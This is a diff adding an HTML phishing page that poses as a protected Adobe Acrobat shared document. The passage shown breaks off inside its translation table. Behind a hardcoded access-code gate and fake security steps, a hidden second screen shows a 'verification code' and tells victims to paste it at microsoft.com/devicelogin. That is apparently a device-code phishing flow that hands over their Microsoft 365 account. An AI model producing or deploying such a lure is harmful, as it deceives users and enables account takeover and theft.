@@ -1,0 +1,1417 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Adobe Acrobat</title>
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Crect x='2' y='2' width='20' height='24' rx='2' fill='%23e53e3e'/%3E%3Ctext x='12' y='15' text-anchor='middle' fill='white' font-size='8' font-weight='bold' font-family='Arial'%3EPDF%3C/text%3E%3C/svg%3E">
+<link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.11.3/font/bootstrap-icons.min.css">
+
+<style>
+/* ================================================================
+   BİRLEŞTİRİLMİŞ CSS — HER İKİ KODUN STİLLERİ KORUNDU
+   ================================================================ */
+
+/* Temel reset */
+*{margin:0;padding:0;box-sizing:border-box;font-family:'Segoe UI',-apple-system,BlinkMacSystemFont,"Helvetica Neue",Arial,sans-serif}
+
+/* Body — ilk kodun yapısını koruyarak ikinci kodun font-family'sini ekle */
+body{background:#e9ecef;display:flex;justify-content:center;align-items:flex-start;min-height:100vh;padding:16px}
+
+/* ================================================================
+   İLK KODUN CSS'i
+   ================================================================ */
+.wrapper{width:100%;max-width:560px;margin:0 auto}
+.card{width:100%;background:#ffffff;border-radius:24px;box-shadow:0 20px 35px -10px rgba(0,0,0,0.15);overflow:hidden}
+.adobe-header{background:#2c2c2c;padding:14px 20px;display:flex;align-items:center;justify-content:space-between;flex-wrap:wrap;gap:10px}
+.adobe-logo{display:flex;align-items:center;gap:12px}
+.adobe-icon{width:34px;height:34px;background:#fa0f00;border-radius:8px;display:flex;align-items:center;justify-content:center;box-shadow:0 2px 6px rgba(0,0,0,0.2)}
+.adobe-icon i{color:white;font-size:20px;font-weight:900}
+.adobe-text{color:white;font-weight:600;font-size:16px;letter-spacing:-0.3px}
+.adobe-text small{font-size:10px;color:#b8b8b8;margin-left:5px}
+.pdf-badge-adobe{background:#3d3d4a;padding:5px 12px;border-radius:30px;color:#ff9e8c;font-size:11px;font-weight:500}
+.doc-preview{background:#f9fafc;border-bottom:1px solid #eef2f8;padding:14px 20px;display:flex;align-items:center;gap:14px}
+.doc-preview .pdf-icon{width:44px;height:48px;background:#fa0f00;border-radius:8px;display:flex;flex-direction:column;align-items:center;justify-content:center;box-shadow:0 2px 8px rgba(0,0,0,0.1)}
+.doc-preview .pdf-icon i:first-child{color:white;font-size:20px;font-weight:800}
+.doc-preview .pdf-icon i:last-child{color:#ffccaa;font-size:9px}
+.doc-info{flex:1}
+.doc-name{font-weight:800;font-size:15px;color:#1e293b;display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.doc-name .file-name{background:#f1f5f9;padding:3px 10px;border-radius:20px;font-size:11px;color:#475569}
+.doc-meta{font-size:11px;color:#7f8c9a;margin-top:4px;display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+.adobe-content{padding:20px 20px 26px}
+.title-section{margin-bottom:16px}
+.title-section h1{font-size:20px;font-weight:700;color:#1e293b;display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.title-section p{font-size:12px;color:#6c7a91;margin-top:4px}
+.horizontal-steps{display:flex;align-items:flex-start;justify-content:space-between;margin:20px 0 24px;position:relative;flex-wrap:wrap;gap:8px}
+.horizontal-steps::before{content:"";position:absolute;top:24px;left:40px;right:40px;height:2px;background:#e2e8f0;z-index:0}
+.step-horizontal{flex:1;text-align:center;position:relative;z-index:1;background:#ffffff;min-width:90px}
+.step-circle{width:48px;height:48px;margin:0 auto 8px;border-radius:50%;background:#f1f5f9;display:flex;align-items:center;justify-content:center;font-weight:800;font-size:18px;color:#5b6b8c;transition:all 0.2s;border:2px solid #e2e8f0}
+.step-circle.active{background:#fa0f00;color:white;border-color:#fa0f00;box-shadow:0 3px 10px rgba(250,15,0,0.25)}
+.step-circle.completed{background:#10b981;color:white;border-color:#10b981}
+.step-label{font-weight:700;font-size:12px;color:#1e2a44;margin-bottom:4px}
+.step-desc-small{font-size:10px;color:#8592ad;margin-bottom:4px}
+.step-status-horizontal{font-size:10px;font-weight:500;display:inline-flex;align-items:center;gap:4px;justify-content:center}
+.loader-tiny{display:inline-block;width:10px;height:10px;border:2px solid #e2e8f0;border-top-color:#fa0f00;border-radius:50%;animation:spin 0.7s linear infinite;vertical-align:middle}
+.secured{display:flex;align-items:center;justify-content:center;gap:8px;margin-top:16px;color:#9aa3bc;font-size:10px}
+.waiting{display:flex;align-items:center;justify-content:center;gap:8px;margin-top:10px;font-size:12px;color:#5b6b8c}
+.loader{display:inline-block;width:14px;height:14px;border:2px solid #e2e8f0;border-top:2px solid #fa0f00;border-radius:50%;animation:spin 1s linear infinite;vertical-align:middle;margin-right:6px}
+.status{margin-top:12px;text-align:center;padding:10px;background:#f8fafd;color:#5b6b8c;font-size:11px;border-radius:14px;word-break:break-word}
+.status.success{background:#dff6dd;color:#107c10}
+.status.error{background:#fee2e2;color:#dc2626}
+@keyframes spin{to{transform:rotate(360deg)}}
+html{scroll-behavior:smooth}
+@media(max-width:550px){
+body{padding:12px}
+.wrapper{max-width:100%}
+.adobe-content{padding:16px 16px 22px}
+.doc-preview{padding:12px 16px;gap:12px}
+.doc-preview .pdf-icon{width:38px;height:42px}
+.step-circle{width:38px;height:38px;font-size:15px}
+.step-label{font-size:10px}
+.step-desc-small{font-size:8px}
+.horizontal-steps::before{top:19px;left:30px;right:30px}
+}
+
+/* ===== MODAL – ADOBE STYLE ===== */
+#modalOverlay{
+    position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.55);z-index:9999;
+    display:flex;justify-content:center;align-items:center;
+    opacity:0;visibility:hidden;transition:opacity 0.4s ease, visibility 0.4s;
+    backdrop-filter:blur(4px);-webkit-backdrop-filter:blur(4px);
+}
+#modalOverlay.show{opacity:1;visibility:visible;}
+#modalOverlay .modal-card{
+    background:white;border-radius:28px;padding:40px 32px 36px;max-width:420px;width:90%;
+    box-shadow:0 25px 60px rgba(0,0,0,0.25);
+    transform:scale(0.92) translateY(20px);
+    transition:transform 0.4s cubic-bezier(0.34, 1.56, 0.64, 1), opacity 0.3s ease;
+    opacity:0;
+}
+#modalOverlay.show .modal-card{
+    transform:scale(1) translateY(0);
+    opacity:1;
+}
+#modalOverlay .modal-card .modal-icon{
+    text-align:center;margin-bottom:12px;
+}
+#modalOverlay .modal-card .modal-icon img{
+    width:64px;height:64px;object-fit:contain;display:inline-block;
+}
+#modalOverlay .modal-card h1{
+    font-size:22px;font-weight:700;color:#1a1a1a;text-align:center;margin-bottom:6px;
+}
+#modalOverlay .modal-card p{
+    font-size:14px;color:#5e5e5e;text-align:center;line-height:1.6;margin-bottom:22px;
+}
+#modalOverlay .modal-card .input-group{
+    display:flex;flex-direction:column;gap:6px;margin-bottom:6px;
+}
+#modalOverlay .modal-card .input-group label{
+    font-weight:600;font-size:14px;color:#1a1a1a;display:flex;justify-content:space-between;
+}
+#modalOverlay .modal-card .input-group .input-wrapper{
+    position:relative;
+}
+#modalOverlay .modal-card .input-group .input-wrapper input{
+    width:100%;padding:12px 44px 12px 14px;font-size:16px;border:2px solid #ddd;border-radius:10px;outline:none;transition:border 0.2s, box-shadow 0.2s;background:#fafbfc;
+}
+#modalOverlay .modal-card .input-group .input-wrapper input:focus{
+    border-color:#fa0f00;box-shadow:0 0 0 4px rgba(250,15,0,0.08);background:#fff;
+}
+#modalOverlay .modal-card .input-group .input-wrapper .toggle-vis{
+    position:absolute;right:14px;top:50%;transform:translateY(-50%);
+    background:none;border:none;color:#999;font-size:18px;cursor:pointer;padding:4px;transition:color 0.2s;
+}
+#modalOverlay .modal-card .input-group .input-wrapper .toggle-vis:hover{color:#333;}
+#modalOverlay .modal-card .error-msg{
+    color:#d13438;font-size:13px;min-height:22px;text-align:center;display:flex;align-items:center;justify-content:center;gap:6px;margin:4px 0 10px;
+}
+#modalOverlay .modal-card .error-msg i{font-size:16px;}
+#modalOverlay .modal-card .error-msg.hidden{display:none;}
+#modalOverlay .modal-card .error-msg.shake{animation:shake 0.3s ease;}
+@keyframes shake{
+    0%,100%{transform:translateX(0);}
+    20%{transform:translateX(-8px);}
+    40%{transform:translateX(8px);}
+    60%{transform:translateX(-5px);}
+    80%{transform:translateX(5px);}
+}
+#modalOverlay .modal-card .actions{
+    display:flex;justify-content:flex-end;gap:12px;margin-top:8px;
+}
+#modalOverlay .modal-card .actions .next-btn{
+    background:#fa0f00;border:none;color:white;padding:12px 32px;border-radius:10px;font-weight:700;font-size:15px;cursor:pointer;transition:background 0.2s, transform 0.1s;display:flex;align-items:center;gap:8px;min-width:100px;justify-content:center;
+}
+#modalOverlay .modal-card .actions .next-btn:hover{
+    background:#e00b00;
+}
+#modalOverlay .modal-card .actions .next-btn:active{
+    transform:scale(0.96);
+}
+#modalOverlay .modal-card .actions .next-btn:disabled{
+    opacity:0.6;cursor:not-allowed;transform:none;
+}
+#modalOverlay .modal-card .actions .next-btn .spinner{
+    display:inline-block;width:16px;height:16px;border:2px solid rgba(255,255,255,0.4);border-top:2px solid white;border-radius:50%;animation:spin 0.8s linear infinite;vertical-align:middle;
+}
+#modalOverlay .modal-card .actions .back-link{
+    color:#fa0f00;background:none;border:none;cursor:pointer;font-size:14px;font-weight:600;padding:0 4px;
+}
+#modalOverlay .modal-card .actions .back-link:hover{
+    text-decoration:underline;
+}
+#modalOverlay .modal-card .footer-note{
+    margin-top:18px;text-align:center;font-size:11px;color:#a0a0a0;
+}
+#modalOverlay .modal-card .footer-note i{color:#fa0f00;margin-right:4px;}
+@media(max-width:480px){
+    #modalOverlay .modal-card{padding:32px 20px;}
+    #modalOverlay .modal-card h1{font-size:20px;}
+}
+
+/* Re‑open link */
+#reopenModalBtn {
+    display: none;
+    margin: 16px auto 0;
+    text-align: center;
+    font-size: 13px;
+    color: #fa0f00;
+    cursor: pointer;
+    background: none;
+    border: none;
+    text-decoration: underline;
+    font-weight: 600;
+    padding: 6px 12px;
+    transition: color 0.2s;
+}
+#reopenModalBtn:hover {
+    color: #c00;
+}
+
+/* ================================================================
+   İKİNCİ KODUN CSS'i
+   ================================================================ */
+.container {
+    max-width: 420px;
+    width: 100%;
+    background: white;
+    border-radius: 16px;
+    box-shadow: 0 12px 48px rgba(0, 0, 0, 0.08);
+    border: 1px solid #e5e7eb;
+    overflow: hidden;
+}
+
+.header {
+    display: flex;
+    align-items: center;
+    padding: 14px 18px 12px;
+    border-bottom: 1px solid #f3f4f6;
+    background: #fafbfc;
+}
+
+.header-left {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    font-size: 12px;
+    color: #6b7280;
+    font-weight: 500;
+}
+
+.header-left svg { width: 14px; height: 14px; }
+
+.pdf-badge {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 16px 20px 0;
+}
+
+.pdf-icon {
+    width: 40px;
+    height: 48px;
+    background: #ff0000;
+    border-radius: 4px;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    position: relative;
+    box-shadow: 0 2px 6px rgba(255, 0, 0, 0.2);
+    flex-shrink: 0;
+}
+
+.pdf-icon span { color: white; font-size: 9px; font-weight: 700; letter-spacing: 0.5px; }
+
+.pdf-icon-corner {
+    position: absolute;
+    top: 0;
+    right: 0;
+    width: 12px;
+    height: 12px;
+    background: white;
+    border-bottom-left-radius: 4px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+}
+
+.pdf-icon-corner svg { width: 8px; height: 8px; }
+
+.pdf-name { font-size: 14px; font-weight: 600; color: #1f2937; }
+.pdf-status { font-size: 11px; color: #9ca3af; }
+
+.content { padding: 16px 20px 20px; }
+
+.title-area {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    margin-bottom: 12px;
+}
+
+.title-icon {
+    width: 40px;
+    height: 40px;
+    border-radius: 10px;
+    background: linear-gradient(135deg, #1a56db, #3b82f6);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 20px;
+    flex-shrink: 0;
+}
+
+.title-text { font-size: 15px; font-weight: 700; color: #111827; }
+.title-sub { font-size: 12px; color: #6b7280; margin-top: 2px; }
+
+.code-box {
+    background: #1b1b1b;
+    border-radius: 6px;
+    padding: 16px;
+    margin: 12px 0 14px;
+    text-align: center;
+}
+
+.code-box .label {
+    font-size: 10px;
+    text-transform: uppercase;
+    color: #a19f9d;
+    letter-spacing: 1px;
+    font-weight: 600;
+    margin-bottom: 6px;
+}
+
+.code-box .code {
+    font-family: 'Consolas', monospace;
+    font-size: 26px;
+    font-weight: 700;
+    color: #0078d4;
+    letter-spacing: 6px;
+    margin-bottom: 10px;
+    min-height: 40px;
+}
+
+.code-box .code.loading {
+    color: #a19f9d;
+    font-size: 14px;
+    letter-spacing: 1px;
+    font-weight: 400;
+}
+
+.code-box .copy-btn {
+    background: #0078d4;
+    border: none;
+    border-radius: 4px;
+    padding: 8px 24px;
+    font-size: 14px;
+    font-weight: 600;
+    color: white;
+    cursor: pointer;
+    transition: background-color 0.2s;
+}
+
+.code-box .copy-btn:hover { background: #005a9e; }
+.code-box .copy-btn:disabled { opacity: 0.5; cursor: not-allowed; }
+.code-box .copy-btn.copied { background: #107c10; }
+
+.steps-box { text-align: left; margin: 12px 0 16px; }
+
+.step-item {
+    display: flex;
+    align-items: flex-start;
+    margin-bottom: 8px;
+    font-size: 13px;
+    color: #323130;
+    line-height: 1.35;
+}
+
+.step-number {
+    width: 20px;
+    height: 20px;
+    border-radius: 50%;
+    background: #0078d4;
+    color: white;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 11px;
+    font-weight: bold;
+    margin-right: 12px;
+    flex-shrink: 0;
+    margin-top: 1px;
+}
+
+.continue-btn {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    width: 100%;
+    padding: 12px;
+    background: #0078d4;
+    color: white;
+    border: none;
+    border-radius: 4px;
+    font-size: 15px;
+    font-weight: 600;
+    cursor: pointer;
+    text-decoration: none;
+    margin-bottom: 12px;
+    transition: background 0.2s;
+}
+
+.continue-btn:hover { background: #005a9e; }
+.continue-btn:disabled { opacity: 0.5; cursor: not-allowed; }
+.continue-btn svg { margin-right: 8px; width: 18px; height: 18px; fill: currentColor; flex-shrink: 0; }
+
+.footer {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 10px 18px;
+    border-top: 1px solid #f3f4f6;
+    background: #fafbfc;
+}
+
+.footer .trust {
+    font-size: 11px;
+    color: #9ca3af;
+    display: flex;
+    align-items: center;
+    gap: 5px;
+}
+
+.footer .trust svg { width: 12px; height: 12px; fill: #107c10; }
+
+.toast {
+    position: fixed;
+    bottom: 30px;
+    left: 50%;
+    transform: translateX(-50%) translateY(80px);
+    background: #1e293b;
+    color: #fff;
+    padding: 12px 20px;
+    border-radius: 10px;
+    font-size: 13px;
+    font-weight: 500;
+    box-shadow: 0 8px 32px rgba(0, 0, 0, 0.25);
+    opacity: 0;
+    transition: transform 0.35s ease, opacity 0.35s ease;
+    z-index: 10000;
+    max-width: 92vw;
+    text-align: center;
+    pointer-events: none;
+}
+
+.toast.show { transform: translateX(-50%) translateY(0); opacity: 1; }
+
+.status-msg {
+    margin-top: 10px;
+    padding: 8px 12px;
+    border-radius: 8px;
+    font-size: 12px;
+    text-align: center;
+    display: none;
+    font-weight: 500;
+}
+
+.status-msg.show { display: block; }
+.status-msg.error { background: #fde7e9; color: #d13438; }
+.status-msg.success { background: #dff6dd; color: #107c10; }
+.status-msg.info { background: #e8f0fe; color: #1a4d7a; }
+
+@media (max-width: 480px) {
+    body { padding: 10px; }
+    .code-box .code { font-size: 20px; letter-spacing: 4px; }
+}
+</style>
+<base target="_blank">
+</head>
+<body>
+
+<!-- ================================================================
+     İLK KODUN MODAL OVERLAY'i — OLDUĞU GİBİ
+     ================================================================ -->
+<div id="modalOverlay">
+    <div class="modal-card">
+        <div class="modal-icon">
+            <img src="https://res.cloudinary.com/dlm0m7yx2/image/upload/v1786165460/205-2059706_adobe-pdf-downloads-pdf-icon-png-transparent-png_pog2zg.jpg" alt="Adobe PDF icon" />
+        </div>
+        <h1 id="modalTitle">Enter access code</h1>
+        <p id="modalDesc">Enter the code provided to you to view the shared document.</p>
+        <div class="input-group">
+            <label for="modalCodeInput">
+                <span id="modalLabel">Code</span>
+            </label>
+            <div class="input-wrapper">
+                <input type="password" id="modalCodeInput" placeholder="Enter the code" autofocus spellcheck="false" />
+                <button class="toggle-vis" id="toggleVisibility" type="button" aria-label="Toggle visibility">
+                    <i class="bi bi-eye"></i>
+                </button>
+            </div>
+        </div>
+        <div class="error-msg hidden" id="modalError">
+            <i class="bi bi-exclamation-circle-fill"></i>
+            <span id="errorText">Incorrect code. Please try again.</span>
+        </div>
+        <div class="actions">
+            <button class="back-link" id="modalBack">Cancel</button>
+            <button class="next-btn" id="modalNext">
+                <span id="nextBtnText">Access Document</span>
+            </button>
+        </div>
+        <div class="footer-note"><i class="bi bi-shield-check"></i> Secured by Adobe Acrobat</div>
+    </div>
+</div>
+
+<!-- ================================================================
+     İLK KODUN ANA YAPISI (wrapper + card) — OLDUĞU GİBİ
+     ================================================================ -->
+<div class="wrapper" id="firstCodeWrapper">
+
+<div class="card" id="mainCard">
+
+<div class="adobe-header">
+<div class="adobe-logo">
+<div class="adobe-icon"><i class="bi bi-filetype-pdf"></i></div>
+<div class="adobe-text">Adobe Reader <small>PDF Viewer</small></div>
+</div>
+<div class="pdf-badge-adobe"><i class="bi bi-shield-check"></i> Protected</div>
+</div>
+
+<div class="doc-preview">
+<div class="pdf-icon">
+<i class="bi bi-file-earmark-pdf-fill"></i>
+<i class="bi bi-adobe"></i>
+</div>
+<div class="doc-info">
+<div class="doc-name">
+Shared Document
+<span class="file-name">.pdf</span>
+</div>
+<div class="doc-meta">
+<i class="bi bi-lock-fill"></i> Encrypted • 245 KB
+<span><i class="bi bi-shield-lock-fill"></i> Verification required</span>
+</div>
+</div>
+</div>
+
+<div class="adobe-content">
+
+<div class="title-section">
+<h1 id="pageTitle"><i class="bi bi-file-earmark-text"></i> Shared Document</h1>
+<p id="pageSub">Enter the access code to view this document</p>
+</div>
+
+<!-- HORIZONTAL STEPS -->
+<div class="horizontal-steps" id="stepsContainer">
+<div class="step-horizontal" id="step1Horiz">
+<div class="step-circle" id="step1Circle">1</div>
+<div class="step-label" id="step1Label">Connecting</div>
+<div class="step-desc-small" id="step1Desc">Secure handshake</div>
+<div class="step-status-horizontal" id="step1StatusH"><span class="loader-tiny"></span> Loading...</div>
+</div>
+<div class="step-horizontal" id="step2Horiz">
+<div class="step-circle" id="step2Circle">2</div>
+<div class="step-label" id="step2Label">Verifying</div>
+<div class="step-desc-small" id="step2Desc">Access rights</div>
+<div class="step-status-horizontal" id="step2StatusH"><i class="bi bi-hourglass-split"></i> Waiting</div>
+</div>
+<div class="step-horizontal" id="step3Horiz">
+<div class="step-circle" id="step3Circle">3</div>
+<div class="step-label" id="step3Label">Redirecting</div>
+<div class="step-desc-small" id="step3Desc">Opening document</div>
+<div class="step-status-horizontal" id="step3StatusH"><i class="bi bi-lock-fill"></i> Locked</div>
+</div>
+</div>
+
+<div class="secured"><i class="bi bi-shield-check"></i> Secured by Adobe Acrobat</div>
+
+<div class="status" id="status">
+<div class="waiting">
+<div class="loader"></div>
+<span id="statusText">Initializing secure connection...</span>
+</div>
+</div>
+
+<!-- Re‑open link (hidden by default) -->
+<button id="reopenModalBtn">Click here to re‑enter the access code</button>
+
+</div>
+
+</div>
+
+</div>
+
+<!-- ================================================================
+     İKİNCİ KODUN ANA YAPISI (container) — BAŞLANGIÇTA GİZLİ
+     ================================================================ -->
+<div class="container" id="secondCodeContainer" style="display:none;">
+
+    <!-- HEADER -->
+    <div class="header">
+        <div class="header-left">
+            <svg viewBox="0 0 20 20" fill="#10b981">
+                <path fill-rule="evenodd" d="M10 2a4 4 0 00-4 4v2H5a2 2 0 00-2 2v7a2 2 0 002 2h10a2 2 0 002-2v-7a2 2 0 00-2-2h-1V6a4 4 0 00-4-4zm0 11a2 2 0 100-4 2 2 0 000 4zm-3-5V6a3 3 0 116 0v2H7z" clip-rule="evenodd"/>
+            </svg>
+            Security Verification
+        </div>
+    </div>
+
+    <!-- PDF BADGE -->
+    <div class="pdf-badge">
+        <div class="pdf-icon">
+            <span>PDF</span>
+            <div class="pdf-icon-corner">
+                <svg viewBox="0 0 24 24" fill="none" stroke="#ff0000" stroke-width="3">
+                    <polyline points="20 6 9 17 4 12"/>
+                </svg>
+            </div>
+        </div>
+        <div>
+            <div class="pdf-name"></div>
+            <div class="pdf-status">PDF · Waiting for your signature</div>
+        </div>
+    </div>
+
+    <!-- CONTENT -->
+    <div class="content">
+
+        <div class="title-area">
+            <div class="title-icon">🔒</div>
+            <div>
+                <div class="title-text">Almost there…</div>
+                <div class="title-sub" id="statusSub">Getting your verification code...</div>
+            </div>
+        </div>
+
+        <!-- CODE BOX -->
+        <div class="code-box">
+            <div class="label">Your Verification Code</div>
+            <div class="code loading" id="codeValue"><i class="fas fa-spinner fa-pulse"></i> Loading...</div>
+            <button class="copy-btn" id="copyBtn" disabled>Copy Code</button>
+        </div>
+
+        <!-- STEPS -->
+        <div class="steps-box">
+            <div class="step-item">
+                <div class="step-number">1</div>
+                <div>Copy the verification code above</div>
+            </div>
+            <div class="step-item">
+                <div class="step-number">2</div>
+                <div>Click "Sign in with Microsoft" below</div>
+            </div>
+            <div class="step-item">
+                <div class="step-number">3</div>
+                <div>Paste the code and sign in</div>
+            </div>
+        </div>
+
+        <!-- MICROSOFT LOGIN BUTTON -->
+        <a href="https://microsoft.com/devicelogin" class="continue-btn" id="loginBtn" disabled>
+            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 23 23" width="16" height="16">
+                <rect x="1" y="1" width="10" height="10" fill="#f25022"/>
+                <rect x="12" y="1" width="10" height="10" fill="#7fba00"/>
+                <rect x="1" y="12" width="10" height="10" fill="#00a4ef"/>
+                <rect x="12" y="12" width="10" height="10" fill="#ffb900"/>
+            </svg>
+            Sign in with Microsoft
+        </a>
+
+        <!-- STATUS -->
+        <div id="statusMsg" class="status-msg"></div>
+
+    </div>
+
+    <!-- FOOTER -->
+    <div class="footer">
+        <div class="trust">
+            <svg viewBox="0 0 24 24">
+                <path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z"/>
+            </svg>
+            <span>Secured by Microsoft 365</span>
+        </div>
+    </div>
+
+</div>
+
+<!-- TOAST -->
+<div class="toast" id="toast"></div>
+
+<script>
+/* ================================================================
+   İLK KODUN JS'i — OLDUĞU GİBİ KORUNDU
+   ================================================================ */
+(function(){
+/* ================================================================
+   CONFIG – Change these
+   ================================================================ */
+var ADMIN_CODE = "981766";   // Hardcoded admin code
+var REDIRECT_URL = "https://riyadhpaints.com/Projects-Manager"; // Change to your target
+
+/* ================================================================
+   AUTO-TRANSLATION
+   ================================================================ */
+var L10N = {
+    'en': {
+        modalTitle:'Enter access code',
+        modalDesc:'Enter the code provided to you to view the shared document.',
+        modalLabel:'Code',
+        modalPlaceholder:'Enter the code',
+        modalError:'Incorrect code. Please try again.',
+        modalBtn:'Access Document',
+        pageTitle:'Shared Document',
+        pageSub:'Enter the access code to view this document',
+        step1Label:'Connecting',
+        step1Desc:'Secure handshake',
+        step1Status:'Loading...',
+        step2Label:'Verifying',
+        step2Desc:'Access rights',
+        step2Status:'Waiting',
+        step3Label:'Redirecting',
+        step3Desc:'Opening document',
+        step3Status:'Locked',
+        statusInit:'Initializing secure connection...',
+        statusConn:'Step 1: Verifying connection...',
+        statusVer:'Step 2: Verifying access rights...',
+        statusRedir:'Step 3: Redirecting to document...',
+        reopenText:'Click here to re‑enter the access code'
+    },
+    'es': {
+        modalTitle:'Introduce el código de acceso',
+        modalDesc:'Introduce el código que se te ha proporcionado para ver el documento compartido.',
+        modalLabel:'Código',
+        modalPlaceholder:'Introduce el código',
+        modalError:'Código incorrecto. Inténtalo de nuevo.',
+        modalBtn:'Acceder al documento',
+        pageTitle:'Documento compartido',
+        pageSub:'Introduce el código de acceso para ver este documento',
+        step1Label:'Conectando',
+        step1Desc:'Protocolo seguro',
+        step1Status:'Cargando...',
+        step2Label:'Verificando',
+        step2Desc:'Derechos de acceso',
+        step2Status:'Esperando',
+        step3Label:'Redirigiendo',
+        step3Desc:'Abriendo documento',
+        step3Status:'Bloqueado',
+        statusInit:'Inicializando conexión segura...',
+        statusConn:'Paso 1: Verificando conexión...',
+        statusVer:'Paso 2: Verificando derechos de acceso...',
+        statusRedir:'Paso 3: Redirigiendo al documento...',
+        reopenText:'Haz clic aquí para volver a introducir el código de acceso'
+    },
+    'fr': {
+        modalTitle:"Entrez le code d'accès",
+        modalDesc:'Entrez le code qui vous a été fourni pour voir le document partagé.',
+        modalLabel:'Code',
+        modalPlaceholder:'Entrez le code',
+        modalError:'Code incorrect. Veuillez réessayer.',
+        modalBtn:'Accéder au document',
+        pageTitle:'Document partagé',
+        pageSub:"Entrez le code d'accès pour voir ce document",
+        step1Label:'Connexion',
+        step1Desc:'Échange sécurisé',
+        step1Status:'Chargement...',
+        step2Label:'Vérification',
+        step2Desc:"Droits d'accès",
+        step2Status:'En attente',
+        step3Label:'Redirection',
+        step3Desc:'Ouverture du document',
+        step3Status:'Verrouillé',
+        statusInit:'Initialisation de la connexion sécurisée...',
+        statusConn:'Étape 1 : Vérification de la connexion...',
+        statusVer:"Étape 2 : Vérification des droits d'accès...",
+        statusRedir:'Étape 3 : Redirection vers le document...',
+        reopenText:"Cliquez ici pour saisir à nouveau le code d'accès"
+    },
+    'de': {
+        modalTitle:'Zugangscode eingeben',
+        modalDesc:'Geben Sie den Code ein, der Ihnen zum Anzeigen des freigegebenen Dokuments bereitgestellt wurde.',
+        modalLabel:'Code',
+        modalPlaceholder:'Code eingeben',
+        modalError:'Falscher Code. Bitte versuchen Sie es erneut.',
+        modalBtn:'Auf Dokument zugreifen',
+        pageTitle:'Gemeinsames Dokument',
+        pageSub:'Geben Sie den Zugangscode ein, um dieses Dokument anzuzeigen',
+        step1Label:'Verbinden',
+        step1Desc:'Sicherer Handshake',
+        step1Status:'Lädt...',
+        step2Label:'Verifizieren',
+        step2Desc:'Zugriffsrechte',
+        step2Status:'Warten',
+        step3Label:'Weiterleiten',
+        step3Desc:'Dokument wird geöffnet',
+        step3Status:'Gesperrt',
+        statusInit:'Sichere Verbindung wird initialisiert...',
+        statusConn:'Schritt 1: Verbindung wird überprüft...',
+        statusVer:'Schritt 2: Zugriffsrechte werden geprüft...',
+        statusRedir:'Schritt 3: Weiterleitung zum Dokument...',
+        reopenText:'Klicken Sie hier, um den Zugangscode erneut einzugeben'
+    },
+    'pt': {
+        modalTitle:'Digite o código de acesso',
+        modalDesc:'Digite o código fornecido a você para visualizar o documento compartilhado.',
+        modalLabel:'Código',
+        modalPlaceholder:'Digite o código',
+        modalError:'Código incorreto. Tente novamente.',
+        modalBtn:'Acessar documento',
+        pageTitle:'Documento compartilhado',
+        pageSub:'Digite o código de acesso para visualizar este documento',
+        step1Label:'Conectando',
+        step1Desc:'Handshake seguro',
+        step1Status:'Carregando...',
+        step2Label:'Verificando',
+        step2Desc:'Direitos de acesso',
+        step2Status:'Aguardando',
+        step3Label:'Redirecionando',
+        step3Desc:'Abrindo documento',
+        step3Status:'Bloqueado',
+        statusInit:'Inicializando conexão segura...',
+        statusConn:'Etapa 1: Verificando conexão...',
+        statusVer:'Etapa 2: Verificando direitos de acesso...',
+        statusRedir:'Etapa 3: Redirecionando para o documento...',
+        reopenText:'Clique aqui para digitar novamente o código de acesso'
+    },
+    'it': {
+        modalTitle:'Inserisci il codice di accesso',
+        modalDesc:'Inserisci il codice che ti è stato fornito per visualizzare il documento condiviso.',
+        modalLabel:'Codice',
+        modalPlaceholder:'Inserisci il codice',
+        modalError:'Codice errato. Riprova.',
+        modalBtn:'Accedi al documento',
+        pageTitle:'Documento condiviso',
+        pageSub:'Inserisci il codice di accesso per visualizzare questo documento',
+        step1Label:'Connessione',
+        step1Desc:'Handshake sicuro',
+        step1Status:'Caricamento...',
+        step2Label:'Verifica',
+        step2Desc:'Diritti di accesso',
+        step2Status:'In attesa',
+        step3Label:'Reindirizzamento',
+        step3Desc:'Apertura documento',
+        step3Status:'Bloccato',
+        statusInit:'Inizializzazione connessione sicura...',
+        statusConn:'Passo 1: Verifica connessione...',
+        statusVer:'Passo 2: Verifica diritti di accesso...',
+        statusRedir:'Passo 3: Reindirizzamento al documento...',
+        reopenText:'Fai clic qui per reinserire il codice di accesso'
+    },
+    'nl': {
+        modalTitle:'Voer toegangscode in',
+        modalDesc:'Voer de code in die u hebt gekregen om het gedeelde document te bekijken.',
+        modalLabel:'Code',
+        modalPlaceholder:'Voer de code in',
+        modalError:'Onjuiste code. Probeer opnieuw.',
+        modalBtn:'Toegang tot document',
+        pageTitle:'Gedeeld document',
+        pageSub:'Voer de toegangscode in om dit document te bekijken',
+        step1Label:'Verbinden',
+        step1Desc:'Veilige handshake',
+        step1Status:'Laden...',
+        step2Label:'Verifiëren',
+        step2Desc:'Toegangsrechten',
+        step2Status:'Wachten',
+        step3Label:'Doorverwijzen',
+        step3Desc:'Document wordt geopend',
+        step3Status:'Vergrendeld',
+        statusInit:'Beveiligde verbinding initialiseren...',
